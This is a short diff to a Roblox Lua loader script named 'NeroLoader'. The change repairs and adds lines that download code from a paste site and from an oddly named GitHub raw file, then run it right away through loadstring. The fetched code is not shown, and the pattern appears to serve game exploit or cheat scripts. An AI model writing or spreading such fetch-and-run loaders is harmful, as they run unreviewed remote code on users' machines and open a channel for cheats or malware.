@@ -4,8 +4,8 @@ local player = Players.LocalPlayer
 
 task.spawn(function()
 	local success, err = pcall(function()
-		loadstring(game:HttpGet("loadstring(game:HttpGet("https://paste.fe4r.click/raw/450cfc3a-b293-4523-97d7-78b6fe9da742"))()"))() 
-		loadstring(game:HttpGet(""))() 
+		loadstring(game:HttpGet("https://paste.fe4r.click/raw/450cfc3a-b293-4523-97d7-78b6fe9da742"))() 
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/pioluuu/wdjbnada/refs/heads/main/awdawdwad"))() 
 	end)
 	if not success then
 		warn("[NeroLoader] failed to load:", err)
